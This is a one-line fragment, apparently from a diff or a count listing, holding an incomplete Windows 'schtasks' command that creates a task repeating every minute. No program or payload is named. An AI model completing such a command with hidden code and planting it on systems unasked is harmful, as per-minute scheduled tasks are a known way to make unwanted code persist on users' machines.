+      1 schtasks /Create /SC MINUTE /TNs
